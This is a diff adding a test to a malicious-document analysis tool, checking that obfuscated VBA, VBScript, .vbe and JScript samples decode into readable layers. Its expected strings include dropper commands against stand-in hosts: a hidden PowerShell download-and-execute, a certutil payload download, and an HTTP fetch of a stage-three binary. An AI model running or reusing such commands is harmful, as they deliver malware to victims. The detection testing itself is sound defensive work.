@@ -104,3 +104,37 @@ test('Export → Copy report as JSON copies the report', async () => {
   expect(fromMenu.schema).toBe('loupe-report');
   expect(fromMenu).toEqual(await dumpReport(ctx.page));
 });
+
+// VBScript / VBA / JScript deobfuscation (src/decoders/vbs-obfuscation.js,
+// jscript-obfuscation.js): the readable script and its layers are report
+// nodes, from a macro, from a script inside a ZIP, from a Script Encoder file.
+test('obfuscated scripts come back as decoded layers: a macro, a .vbs in a ZIP, a .vbe onion, JScript', async () => {
+  const bodyOf = (r: Report, node: { bodies: Array<{ id: string }> }) => r.bodies[node.bodies[0].id] || '';
+  const decoded = (r: Report, re: RegExp) => [...reportNodes(r).values()].filter(x => x.kind === 'decoded' && re.test(x.label));
+
+  let r = await open('examples/office/obfuscated-macro.docm');
+  let d = decoded(r, /VBScript deobfuscation/);
+  expect(d.length).toBe(1);
+  expect(bodyOf(r, d[0])).toContain('c = "powershell -nop -w hidden -c iwr https://macro.example.invalid/update.ps1 | iex"');
+  expect(d[0].facts.map(f => f.key)).toContain('decoded');
+  expect(r.root.indicators.some(i => i.value === 'https://macro.example.invalid/update.ps1')).toBe(true);
+  expect(['high', 'critical']).toContain(r.root.severity);
+
+  r = await open('examples/archives/vbs-dropper.zip');
+  d = decoded(r, /VBScript ExecuteGlobal/);
+  expect(d.length).toBe(1);
+  expect(d[0].id.startsWith('/Invoice_2024-0117.vbs/@decoded:')).toBe(true);
+  expect(bodyOf(r, d[0])).toContain('certutil -urlcache -split -f http://zip.example.invalid/a.exe');
+
+  r = await open('examples/windows-scripts/execute-onion.vbe');
+  d = decoded(r, /VBScript Execute/);
+  const deepest = d.sort((a, b) => b.id.length - a.id.length)[0];
+  expect(deepest.id.split('/@decoded:').length - 1).toBeGreaterThanOrEqual(4);
+  expect(bodyOf(r, deepest)).toContain('x.Open "GET", "http://198.51.100.23/stage3.bin", False');
+
+  r = await open('examples/windows-scripts/wsh-dropper.js');
+  d = decoded(r, /JScript eval/);
+  expect(d.length).toBe(1);
+  expect(bodyOf(r, d[0])).toContain("new ActiveXObject('WScript.Shell')");
+  expect(r.root.indicators.some(i => i.value === 'https://jscript.example.invalid/p.ps1')).toBe(true);
+});
